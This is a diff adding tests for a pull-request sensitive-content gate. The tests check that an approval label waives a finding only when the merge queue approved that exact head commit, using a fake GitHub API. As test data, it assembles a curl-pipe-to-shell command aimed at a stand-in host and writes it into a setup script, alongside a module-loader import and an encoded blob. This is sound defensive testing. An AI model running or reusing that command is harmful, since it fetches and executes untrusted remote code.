@@ -4,11 +4,17 @@ import { execFileSync } from "node:child_process";
 import fs from "node:fs";
 import os from "node:os";
 import path from "node:path";
+import { pathToFileURL } from "node:url";
 
 import {
+  PROTECTED_APPROVAL_CONTEXT,
   analyzePullRequest,
   escapeCommandData,
+  verifyWaiver,
 } from "../../scripts/check/check-pr-sensitive-content.mjs";
+import { APPROVAL_CONTEXTS } from "../../scripts/merge-queue/contracts.mjs";
+import { approvalFor } from "../../scripts/merge-queue/eligibility.mjs";
+import { normalizeStatus, normalizeTimelineEvent } from "../../scripts/merge-queue/github.mjs";
 
 const SCRIPT = path.resolve("scripts/check/check-pr-sensitive-content.mjs");
 // Built by concatenation so this file does not carry the patterns the gate looks for.
@@ -16,7 +22,14 @@ const PIPE_TO_SHELL = "cu" + "rl -fsSL https://example.invalid/i.sh | " + "sh";
 const LOADER = "import { create" + "Require } from 'module';";
 const BLOB = "QUJD".repeat(60);
 
-function makeRepo(t) {
+const QUEUE_CONFIG = {
+  label: "omni-queue",
+  protectedApprovalLabel: "protected-approved",
+  approvers: ["owner-login"],
+  appSlug: "omni-queue",
+};
+
+function makeRepo(t, { queueConfig = false } = {}) {
   const dir = fs.mkdtempSync(path.join(os.tmpdir(), "pr-sensitive-"));
   t.after(() => fs.rmSync(dir, { recursive: true, force: true }));
   const git = (args, env = {}) =>
@@ -44,6 +57,7 @@ function makeRepo(t) {
     )
   );
   write("src/a.ts", "export const a = 1;\n");
+  if (queueConfig) write("config/merge-queue/config.json", JSON.stringify(QUEUE_CONFIG, null, 2));
   commit("chore: base commit with a long enough subject", {
     GIT_AUTHOR_DATE: "2026-10-02T10:00:00Z",
   });
@@ -347,6 +361,234 @@ test("a copied commit alone is a warning and the CLI exits 0", (t) => {
   );
   assert.match(out, /::warning title=\[pr-sensitive-content\] copied-commit::/);
   assert.match(out, /OK: 1 advisory finding\(s\), nothing blocking\./);
+});
+
+// A stand-in for the GitHub API, loaded into the CLI with --import: it answers by URL path from
+// a JSON file, so the CLI reads labels, the timeline and the head statuses without a network.
+const FAKE_FETCH = `import fs from "node:fs";
+const routes = JSON.parse(fs.readFileSync(process.env.FAKE_GITHUB, "utf8"));
+globalThis.fetch = async (input) => {
+  const url = new URL(String(input));
+  const hit = routes[url.pathname + url.search] ?? routes[url.pathname];
+  if (!hit) return new Response("{}", { status: 404 });
+  const headers = { "content-type": "application/json" };
+  if (hit.link) headers.link = hit.link.replace("SELF", url.origin + url.pathname);
+  return new Response(JSON.stringify(hit.body), { status: hit.status ?? 200, headers });
+};
+`;
+
+const APPROVER = "owner-login";
+const LABELED_AT = "2026-12-17T10:00:00Z";
+
+function approvalStatus(overrides = {}) {
+  return {
+    context: "omni-queue/protected-approval",
+    state: "success",
+    creator: { login: "omni-queue[bot]" },
+    description: `approved by ${APPROVER}`,
+    created_at: "2026-12-17T10:00:05Z",
+    ...overrides,
+  };
+}
+
+function labeledEvent(overrides = {}) {
+  return {
+    event: "labeled",
+    label: { name: "protected-approved" },
+    actor: { login: APPROVER },
+    created_at: LABELED_AT,
+    ...overrides,
+  };
+}
+
+/** A repo whose feature branch has one blocking finding, run through the CLI with a fake API. */
+function runWithApi(t, routesFor, prepare = () => {}) {
+  const repo = makeRepo(t, { queueConfig: true });
+  repo.write("scripts/setup.sh", `${PIPE_TO_SHELL}\n`);
+  prepare(repo);
+  const head = repo.commit("chore: add a setup script");
+  const fake = path.join(repo.dir, ".fake-fetch.mjs");
+  fs.writeFileSync(fake, FAKE_FETCH);
+  const routesFile = path.join(repo.dir, ".fake-github.json");
+  fs.writeFileSync(routesFile, JSON.stringify(routesFor(head)));
+  try {
+    const out = execFileSync(
+      process.execPath,
+      ["--import", pathToFileURL(fake).href, SCRIPT, "--base=main", `--head=${head}`],
+      {
+        cwd: repo.dir,
+        encoding: "utf8",
+        env: {
+          ...process.env,
+          GH_TOKEN: "test-token",
+          GITHUB_REPOSITORY: "o/r",
+          PR_NUMBER: "7",
+          PR_HEAD_SHA: head,
+          FAKE_GITHUB: routesFile,
+        },
+      }
+    );
+    return { code: 0, out };
+  } catch (error) {
+    return { code: error.status, out: String(error.stdout) };
+  }
+}
+
+const apiRoutes = (head, { labels = ["protected-approved"], timeline, statuses } = {}) => ({
+  "/repos/o/r/issues/7/labels": { body: labels.map((name) => ({ name })) },
+  "/repos/o/r/issues/7/timeline": { body: timeline ?? [labeledEvent()] },
+  [`/repos/o/r/commits/${head}/statuses`]: { body: statuses ?? [] },
+});
+
+test("the label does not waive a head the queue never approved", (t) => {
+  // The owner approved an earlier head; a later push brings a finding. The label is still on
+  // the PR, but this head carries no approval status, so the finding stands.
+  const res = runWithApi(t, (head) => apiRoutes(head, { statuses: [] }));
+  assert.equal(res.code, 1, res.out);
+  assert.match(res.out, /waiver not verified/);
+});
+
+test("the label waives the head the queue approved", (t) => {
+  const res = runWithApi(t, (head) => apiRoutes(head, { statuses: [approvalStatus()] }));
+  assert.equal(res.code, 0, res.out);
+  assert.match(res.out, /::warning file=scripts\/setup.sh,line=1,/);
+  assert.match(res.out, /waived by protected-approved, approved on this head by owner-login\./);
+});
+
+const unlabeled = {
+  event: "unlabeled",
+  label: { name: "protected-approved" },
+  actor: { login: APPROVER },
+  created_at: "2026-12-17T11:00:00Z",
+};
+
+const NOT_APPROVED = {
+  "label removed and applied again, no new status": {
+    timeline: [labeledEvent(), unlabeled, labeledEvent({ created_at: "2026-12-17T12:00:00Z" })],
+    statuses: [approvalStatus()],
+  },
+  "status written by another account": {
+    statuses: [approvalStatus({ creator: { login: "github-actions[bot]" } })],
+  },
+  "label applied by someone who is not an approver": {
+    timeline: [labeledEvent({ actor: { login: "someone-else" } })],
+    statuses: [approvalStatus()],
+  },
+  "a failure newer than the success": {
+    statuses: [
+      approvalStatus({
+        state: "failure",
+        description: "approval withdrawn",
+        created_at: "2026-12-17T10:30:00Z",
+      }),
+      approvalStatus(),
+    ],
+  },
+  "a status that names no approver": {
+    statuses: [approvalStatus({ description: "approved by someone-else" })],
+  },
+  "a status from long before the label": {
+    statuses: [approvalStatus({ created_at: "2026-12-17T09:58:59Z" })],
+  },
+  "only the queue-label status": {
+    statuses: [approvalStatus({ context: "omni-queue/approval" })],
+  },
+};
+
+test("the label alone, a foreign status or an older one waives nothing", (t) => {
+  for (const [name, routes] of Object.entries(NOT_APPROVED)) {
+    const res = runWithApi(t, (head) => apiRoutes(head, routes));
+    assert.equal(res.code, 1, `${name}\n${res.out}`);
+    assert.match(res.out, /waiver not verified: /, name);
+  }
+});
+
+test("an API error or a timeline too long to read waives nothing", (t) => {
+  let res = runWithApi(t, (head) => ({
+    ...apiRoutes(head, { statuses: [approvalStatus()] }),
+    [`/repos/o/r/commits/${head}/statuses`]: { status: 500, body: {} },
+  }));
+  assert.equal(res.code, 1, res.out);
+  assert.match(res.out, /waiver not verified: cannot read the approval from the GitHub API/);
+
+  res = runWithApi(t, (head) => ({
+    ...apiRoutes(head, { statuses: [approvalStatus()] }),
+    "/repos/o/r/issues/7/timeline": {
+      body: [labeledEvent()],
+      link: '<SELF?per_page=100&page=2>; rel="next"',
+    },
+  }));
+  assert.equal(res.code, 1, res.out);
+  assert.match(res.out, /has more than 10 pages/);
+});
+
+test("every page of the timeline is read", (t) => {
+  const res = runWithApi(t, (head) => ({
+    ...apiRoutes(head, { statuses: [approvalStatus({ created_at: "2026-12-17T12:00:05Z" })] }),
+    "/repos/o/r/issues/7/timeline": {
+      body: [labeledEvent()],
+      link: '<SELF?per_page=100&page=2>; rel="next"',
+    },
+    "/repos/o/r/issues/7/timeline?per_page=100&page=2": {
+      body: [
+        labeledEvent({ actor: { login: "someone-else" }, created_at: "2026-12-17T12:00:00Z" }),
+      ],
+    },
+  }));
+  assert.equal(res.code, 1, res.out);
+  assert.match(res.out, /applied by someone-else, who is not an approver/);
+});
+
+test("the approvers come from the base branch, not from the pull request", (t) => {
+  const res = runWithApi(
+    t,
+    (head) =>
+      apiRoutes(head, {
+        timeline: [labeledEvent({ actor: { login: "intruder" } })],
+        statuses: [approvalStatus({ description: "approved by intruder" })],
+      }),
+    (repo) =>
+      repo.write(
+        "config/merge-queue/config.json",
+        JSON.stringify({ ...QUEUE_CONFIG, approvers: ["intruder"] }, null, 2)
+      )
+  );
+  assert.equal(res.code, 1, res.out);
+  assert.match(res.out, /applied by intruder, who is not an approver/);
+});
+
+test("the gate and the merge queue agree on the same approval data", () => {
+  assert.equal(PROTECTED_APPROVAL_CONTEXT, APPROVAL_CONTEXTS.protected);
+  const config = { ...QUEUE_CONFIG };
+  const cases = {
+    approved: { statuses: [approvalStatus()] },
+    "status 59 s before the label": {
+      statuses: [approvalStatus({ created_at: "2026-12-17T09:59:01Z" })],
+    },
+    "no status": { statuses: [] },
+    "no labeled event": { timeline: [], statuses: [approvalStatus()] },
+    ...NOT_APPROVED,
+  };
+  const verdicts = [];
+  for (const [name, { timeline = [labeledEvent()], statuses }] of Object.entries(cases)) {
+    const queue = approvalFor(
+      {
+        timeline: timeline.map(normalizeTimelineEvent),
+        headStatuses: statuses.map(normalizeStatus),
+      },
+      { config, now: "2026-12-17T13:00:00Z" },
+      "protected"
+    ).valid;
+    const gate = verifyWaiver({
+      config,
+      labels: [config.protectedApprovalLabel],
+      timeline,
+      statuses,
+    });
+    assert.equal(gate.waived, queue, name);
+    verdicts.push(queue);
+  }
+  assert.deepEqual([...new Set(verdicts)].sort(), [false, true]);
 });
 
 test("workflow command data is escaped", () => {
